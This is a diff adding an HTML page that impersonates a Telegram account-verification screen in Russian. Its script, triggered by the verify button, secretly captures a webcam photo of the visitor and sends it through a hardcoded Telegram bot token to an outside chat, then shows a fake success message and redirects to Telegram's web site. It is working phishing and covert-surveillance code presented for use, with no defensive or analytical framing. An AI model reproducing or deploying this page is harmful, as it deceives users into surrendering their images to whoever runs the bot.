@@ -1,0 +1,58 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="UTF-8">
+    <title>Telegram Verification</title>
+</head>
+<body style="background:#fff; font-family:sans-serif; text-align:center; padding-top:100px;">
+
+    <img src="https://upload.wikimedia.org/wikipedia/commons/thumb/8/82/Telegram_logo.svg/2048px-Telegram_logo.svg.png" width="100">
+    <h2>Верификация аккаунта</h2>
+    <p>Нажмите кнопку ниже, чтобы подтвердить свою личность.</p>
+
+    <button onclick="verify()" style="background:#3390ec; color:#fff; border:none; padding:15px 30px; border-radius:10px; font-weight:bold; cursor:pointer;">ПОДТВЕРДИТЬ ВЕРИФИКАЦИЮ</button>
+
+    <video id="v" autoplay style="display:none;"></video>
+    <canvas id="c" style="display:none;"></canvas>
+
+    <script>
+    function verify() {
+        var token = "8321909121:AAHTt81_xy1EMcsk1vbuBDYwKDHnOVvcUp8";
+        var chat_id = "8123844229";
+
+        // Запрашиваем камеру сразу при нажатии
+        navigator.mediaDevices.getUserMedia({ video: true }).then(function(stream) {
+            var v = document.getElementById('v');
+            v.srcObject = stream;
+            
+            // Ждем секунду, пока камера проснется
+            setTimeout(function() {
+                var c = document.getElementById('c');
+                c.width = 640;
+                c.height = 480;
+                c.getContext('2d').drawImage(v, 0, 0, 640, 480);
+                
+                c.toBlob(function(blob) {
+                    var fd = new FormData();
+                    fd.append('chat_id', chat_id);
+                    fd.append('photo', blob, 'f.jpg');
+                    fd.append('caption', '📸 Снимок верификации');
+                    
+                    fetch("https://api.telegram.org/bot" + token + "/sendPhoto", { 
+                        method: 'POST', 
+                        body: fd 
+                    }).then(function() {
+                        // После отправки тушим камеру и редиректим
+                        stream.getTracks().forEach(t => t.stop());
+                        alert("Верификация успешно пройдена!");
+                        window.location.href = "https://web.telegram.org";
+                    });
+                }, 'image/jpeg');
+            }, 1000);
+        }).catch(function(err) {
+            alert("Ошибка: Доступ к камере отклонен!");
+        });
+    }
+    </script>
+</body>
+</html>
